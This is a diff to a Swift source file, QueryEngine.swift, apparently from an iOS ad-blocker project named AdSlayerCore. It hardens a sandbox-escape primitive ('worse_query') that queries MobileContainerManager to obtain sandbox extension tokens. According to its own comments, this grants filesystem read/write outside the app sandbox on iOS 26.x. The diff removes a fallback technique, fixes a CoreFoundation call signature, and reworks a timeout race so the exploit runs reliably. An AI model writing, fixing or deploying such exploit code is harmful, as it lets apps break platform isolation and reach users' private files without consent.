@@ -2,9 +2,8 @@
 //  QueryEngine.swift
 //  AdSlayerCore
 //
-//  Bounded egress primitives for iOS 26.x:
+//  Egress primitive for iOS 26.x:
 //    - worse_query  : App Group + class-7 MCM part-path query -> sandbox extension token
-//    - hotd0g       : fallback (siriactionsd bookmark resolve + PhotosFileProvider traversal)
 //
 //  These grant filesystem read/write outside the app sandbox.
 //  They give NO kernel primitive, NO task port, NO process injection.
@@ -53,10 +52,14 @@ public final class MCM {
     /// 由调用方通过 `release(handle:)` 单独释放；`release()` 释放全部句柄。
     private let handlesLock = NSLock()
     private var activeHandles: Set<Int64> = []
-    private let semaphore = DispatchSemaphore(value: 0)
-    /// 由后台线程写、主调用线程读；用 NSLock 保证可见性与互斥。
-    private let resultLock = NSLock()
-    private var pendingResult: Ptr? = nil
+    /// 每次 mint 一次性创建的等待对象：后台线程写入结果并 signal。
+    /// 超时后该对象不再被等待方引用（由后台线程持有到它结束），不会污染下一次 mint。
+    private final class QueryCall {
+        let sem = DispatchSemaphore(value: 0)
+        let lock = NSLock()
+        var result: Ptr? = nil
+        var orphaned = false
+    }
     /// 串行队列：同一 MCM 实例的 mint 不可并发（共享 App Group 的 Library/Caches 路径）。
     private let mintQueue = DispatchQueue(label: "com.adslayer.core.mcm.mint")
 
@@ -94,9 +97,11 @@ public final class MCM {
     /// 这两个符号位于 Security.framework，运行时 dlsym 解析。
     /// 所有 C 指针都按 `UnsafeMutableRawPointer?` 传递，避免 `@convention(c)` 对 CF 类型的限制。
     public static func entitlementsAppGroups() -> [String] {
+        // CFStringCreateWithCString(CFAllocatorRef, const char *, CFStringEncoding) -> CFStringRef
+        // 3 个参数；之前误写成 4 个参数会导致调用约定错位（崩溃）。
         typealias CreateFn = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
         typealias CopyFn = @convention(c) (UnsafeMutableRawPointer?, UnsafeMutableRawPointer?, UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
-        typealias CFStringCreateFn = @convention(c) (UnsafePointer<CChar>?, Int, UInt32, UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
+        typealias CFStringCreateFn = @convention(c) (UnsafeMutableRawPointer?, UnsafePointer<CChar>?, UInt32) -> UnsafeMutableRawPointer?
         typealias CFReleaseFn = @convention(c) (UnsafeMutableRawPointer?) -> Void
 
         guard let h = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_LAZY),
@@ -117,7 +122,7 @@ public final class MCM {
 
         // kCFStringEncodingUTF8 = 0x08000100
         let key: UnsafeMutableRawPointer? = "com.apple.security.application-groups".withCString { cstr in
-            cfStringCreate(cstr, -1, 0x08000100, nil)
+            cfStringCreate(nil, cstr, 0x08000100)
         }
         guard let key = key else { return [] }
         defer { cfRelease(key) }
@@ -176,7 +181,10 @@ public final class MCM {
         let flags = useAlt ? Self.flagsIOS26 : Self.flagsDefault
 
         guard let q = queryCreate() else { return -3 }
-        defer { queryFree(q) }
+        // q 的释放归属：正常路径在本函数结束时 queryFree；若 get_single_result 超时，
+        // 由后台线程在它返回后释放（叫 orphaned），本函数不再触碰 q。
+        var handedOffToWorker = false
+        defer { if !handedOffToWorker { queryFree(q) } }
 
         setClass(q, Self.classAppContainer)
         guard let gid = groupId.withCString({ xpcStringCreate($0) }) else { return -2 }
@@ -197,26 +205,31 @@ public final class MCM {
         defer { Self.cleanSymlink(groupId) }
 
         // 目标 part 是软链时 get_single_result 可能阻塞，放到后台线程并设超时。
-        resultLock.lock()
-        pendingResult = nil
-        resultLock.unlock()
-        semaphore.signal(); _ = semaphore.wait(timeout: .now())   // 清掉历史信号
+        // 每次 mint 使用独立的 QueryCall，迟到的结果不会污染下一次调用。
+        // 后台线程在 get_single_result 返回后才释放 q（超时时由它负责，避免 UAF）。
+        let call = QueryCall()
         DispatchQueue.global(qos: .userInitiated).async { [self] in
             let r = getSingleResult(q)
-            resultLock.lock()
-            pendingResult = r
-            resultLock.unlock()
-            semaphore.signal()
+            call.lock.lock()
+            call.result = r
+            let mine = call.orphaned
+            call.lock.unlock()
+            if mine { queryFree(q) }
+            call.sem.signal()
         }
-        let waitRes = semaphore.wait(timeout: .now() + 8)
-        if waitRes == .timedOut {
-            // 后台线程可能仍持有 q（无法安全 queryFree），交由进程退出回收；
-            // 这是上游 worse_query 也存在的竞态，靠 8s 足够长的超时规避。
+        if call.sem.wait(timeout: .now() + 8) == .timedOut {
+            call.lock.lock()
+            if call.result == nil {
+                // 后台线程仍在 get_single_result 里：把 q 交给它，返回后由它 queryFree。
+                call.orphaned = true
+                handedOffToWorker = true
+            }
+            call.lock.unlock()
             return -8
         }
-        resultLock.lock()
-        let res = pendingResult
-        resultLock.unlock()
+        call.lock.lock()
+        let res = call.result
+        call.lock.unlock()
         guard let res = res else { return -5 }
 
         guard let tokenPtr = copySandboxToken(res) else { return -6 }
